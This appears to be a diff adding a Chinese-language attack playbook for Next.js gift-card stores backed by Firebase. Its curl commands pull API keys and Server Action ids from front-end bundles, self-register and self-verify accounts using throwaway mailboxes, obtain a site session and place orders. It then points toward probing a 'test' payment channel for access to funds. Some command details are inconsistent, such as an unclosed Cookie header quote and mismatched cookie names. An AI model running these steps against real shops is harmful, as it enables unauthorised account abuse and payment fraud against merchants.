@@ -1,0 +1,78 @@
+# Next.js 礼品卡商城 Firebase 自助注册→用户会话
+
+## 适用指纹
+- Next.js App Router 商城（有 /en/login 等 locale 路由、`Next-Action` 头调 Server Action、`_next/static/chunks/` chunk）。
+- 前端 chunk 内出现 `target190.example.com` / `firebase` initializeApp 配置，或 "Reloadly" 白牌礼品卡模板。
+- 会话 Cookie 为 JWT（如 `gc_session`），payload 含 `sub`/`role`。
+
+## 前置
+- 可收信的临时邮箱（mailinator / mail.tm 等公开服务即可），无需人工审核。
+- 网络可达 googleapis（identitytoolkit）与目标站；代理环境加 `-x http://127.0.0.1:7891`。
+
+## 步骤
+
+### 1) 从静态 bundle 抠 Firebase Web 配置 + Server Action id
+```bash
+# 打开登录页，抓 <script src> 里的 chunk，或直接全量 grep
+curl -s https://TARGET/en/login | grep -oE '/_next/static/chunks/[^"]+\.js'
+curl -s https://TARGET/_next/static/chunks/<chunk>.js \
+ | grep -oE 'AIzaSy[A-Za-z0-9_\-]{20,}|projectId:"[^"]+"|appId:"[^"]+"|Next-Action'
+# firebaseSignIn action id 形如 402768d63c32ff82c4430d1c10bbd716f4978888（32 hex）
+```
+Web 配置属**设计上公开可见**，泄露本身 low；价值在于它把 Firebase 项目变成可匿名调用的注册 API。
+
+### 2) 匿名注册（accounts:signUp）
+```bash
+KEY=<apiKey>
+curl -s -X POST "https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=$KEY" \
+ -H 'Content-Type: application/json' \
+ -d '{"email":"<可控邮箱>","password":"Passw0rd!123","returnSecureToken":true}'
+# → 200 {idToken, localId, email}
+```
+
+### 3) 自助完成邮箱验证
+```bash
+curl -s -X POST "https://identitytoolkit.googleapis.com/v1/accounts:sendOobCode?key=$KEY" \
+ -H 'Content-Type: application/json' \
+ -d "{\"requestType\":\"VERIFY_EMAIL\",\"idToken\":\"$IDT\"}"
+# 去邮箱取 https://.../oobCode=XXX 里的 oobCode
+curl -s -X POST "https://identitytoolkit.googleapis.com/v1/accounts:update?key=$KEY" \
+ -H 'Content-Type: application/json' -d "{\"oobCode\":\"$OOB\"}"
+# → emailVerified: true
+# 刷新 idToken（邮箱验证后旧 token 的 email_verified 可能仍为 false）:
+curl -s -X POST "https://identitytoolkit.googleapis.com/v1/accounts:signInWithPassword?key=$KEY" \
+ -H 'Content-Type: application/json' \
+ -d '{"email":"<邮箱>","password":"Passw0rd!123","returnSecureToken":true}'
+```
+
+### 4) 用 idToken 换站内会话（Server Action）
+```bash
+curl -s -i -X POST "https://TARGET/en/login" \
+ -H 'Next-Action: <firebaseSignIn_action_id>' \
+ -H 'Content-Type: application/json' \
+ -d "[{\"idToken\":\"$IDT\",\"locale\":\"en\",\"next\":null,\"name\":\"probe\"}]"
+# 期望 HTTP 303 + set-cookie: PHPSESSID=XXXXXXXXXXXXXXXXXXXXXXXXXX
+```
+**判据**：
+- 未验证 idToken → `{"error":"email_not_verified"}`（说明确有校验，**不是**绕过）。
+- 已验证 → 303 + `gc_session` JWT，解 base64 得 `{"sub":"<uid>","role":"USER"}`。
+
+### 5) 进入下单面
+```bash
+curl -s -i -X POST "https://TARGET/en/gift-cards/<productId>" \
+ -H 'Next-Action: <buyGiftCard_action_id>' \
+ -H "Cookie: PHPSESSID=XXXXXXXXXXXXXXXXXXXXXXXXXX
+ -H 'Content-Type: application/json' \
+ -d '["en",{"productId":<productId>,"denomination":20,"quantity":1}]'
+# → 303 orderId=..., total=..., methods=["wallet","test"]
+```
+
+## 失败常见原因
+- `email` 已被注册 → 改用新邮箱或走 signInWithPassword。
+- action id 会随部署轮换：每次重新从 chunk 抓，不要硬记。
+- chunk 被拆包/混淆：优先找含 `firebase` 关键字或 `initializeApp` 的 chunk；也可在浏览器 DevTools Network 里搜 `identitytoolkit` 请求。
+- `email_not_verified`：确认已执行 accounts:update 并**重新取 idToken**。
+- 303 但无 Cookie：检查是否带了正确 `Next-Action` 与 body 为数组包裹的 JSON（Next Server Action 报文格式）。
+
+## 后续面（本条未验证，勿当结论）
+- 下单后仅进 /checkout，结算通道出现 `wallet` + `test`；`test` 通道的置付/取码动作**尚未枚举验证**，资金未到账。要判断能否打到资金面，需继续验证 test 通道是否真发货/真扣款。
